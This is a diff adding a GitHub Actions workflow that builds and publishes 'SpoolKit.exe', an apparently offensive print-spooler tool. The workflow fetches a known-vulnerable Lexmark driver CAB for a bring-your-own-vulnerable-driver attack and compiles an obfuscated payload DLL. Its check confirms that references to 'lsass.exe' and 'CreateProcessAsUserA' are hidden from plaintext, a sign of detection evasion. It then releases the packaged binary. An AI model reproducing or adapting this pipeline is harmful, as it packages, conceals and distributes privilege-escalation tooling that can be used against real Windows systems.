@@ -1,0 +1,71 @@
+name: build-and-release
+
+# Triggered by pushing a version tag (v*) or manually from the Actions tab.
+# Builds the hardened payload DLL, embeds it, compiles SpoolKit.exe and
+# creates the GitHub release with the binary attached.
+
+on:
+  push:
+    tags:
+      - 'v*'
+  workflow_dispatch: {}
+
+permissions:
+  contents: write
+
+jobs:
+  release:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install toolchain (mingw-w64 + mono mcs)
+        run: |
+          sudo apt-get update
+          sudo apt-get install -y --no-install-recommends mingw-w64 mono-mcs curl
+
+      - name: Fetch embedded BYOVD driver (Lexmark ACIDDAMAGE CAB)
+        run: |
+          mkdir -p drivers
+          curl -fsSL -o drivers/LMUD1o40.cab \
+            https://github.com/jacob-baines/concealed_position/raw/main/cab_files/ACIDDAMAGE/LMUD1o40.cab
+
+      - name: Build hardened payload DLL (full flavor)
+        run: |
+          python3 payload_build.py \
+            --gcc x86_64-w64-mingw32-gcc \
+            --windres x86_64-w64-mingw32-windres \
+            --objcopy x86_64-w64-mingw32-objcopy
+
+      - name: Embed payload + compile SpoolKit.exe
+        run: |
+          python3 -c "import payload_build; payload_build.embed()"
+          mcs -out:SpoolKit.exe -r:System.ServiceProcess.dll \
+            -resource:drivers/LMUD1o40.cab,LexmarkCab.cab \
+            SpoolKit.cs Payload.cs Drivers.cs
+
+      - name: Verify artifacts
+        run: |
+          ls -la SpoolKit.exe payload/payload.dll
+          python3 - <<'EOF'
+          import sys
+          sys.path.insert(0, '.')
+          from payload_build import pe_sections
+          data = open('payload/payload.dll', 'rb').read()
+          secs, _, _ = pe_sections(data)
+          names = [n.decode() for n, *_ in secs]
+          assert b'lsass.exe' not in data and b'CreateProcessAsUserA' not in data, \
+              'plaintext payload strings leaked'
+          assert b'.dat2' in names, '.dat2 section missing'
+          print('payload verification OK — sections:', names)
+          EOF
+
+      - name: Create GitHub release
+        if: startsWith(github.ref, 'refs/tags/')
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          gh release create "$GITHUB_REF_NAME" SpoolKit.exe \
+            --repo "$GITHUB_REPOSITORY" \
+            --title "SpoolKit $GITHUB_REF_NAME" \
+            --generate-notes
